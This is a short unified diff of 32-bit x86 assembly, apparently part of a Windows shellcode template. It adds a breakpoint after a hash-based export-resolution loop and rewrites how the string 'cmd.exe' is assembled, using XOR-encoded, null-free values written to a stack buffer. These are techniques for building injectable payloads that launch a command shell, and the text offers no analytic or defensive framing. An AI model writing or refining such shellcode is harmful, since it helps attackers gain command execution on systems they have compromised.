@@ -129,6 +129,7 @@ inc_next:
     mov  eax, [ebp-0x14]
     cmp ecx, eax
     jl find_export_loop
+    int3                        ; hash not found
 ; -- Main --
 
 ; __ALIGNMENT_NOPS__
@@ -214,14 +215,16 @@ main:
 
 ; -- String Construction --
 
-; --- cmd: "cmd.exe" (push) ---
-; emit_push: "cmd.exe" (null-safe)
-; ESP = pointer to "cmd.exe\0" after pushes
+; --- cmd: "cmd.exe" (mov) ---
+    lea  edi, [ebp-0x2fc]
+; emit_mov: "cmd.exe" (null-safe)
+; 8 bytes written to [edi]
 
-    push 0x01647964
-    xor  dword ptr [esp], 0x01010101
-    push 0x2e646d63
-    mov  esi, esp        ; ESI = "cmd.exe"
+    mov  eax, 0x2e646d63
+    mov  [edi], eax
+    mov  eax, 0x01647964
+    xor  eax, 0x01010101  ; decode -> 0x00657865
+    mov  [edi+0x4], eax
 
 ; -- Structure Initialization --
 
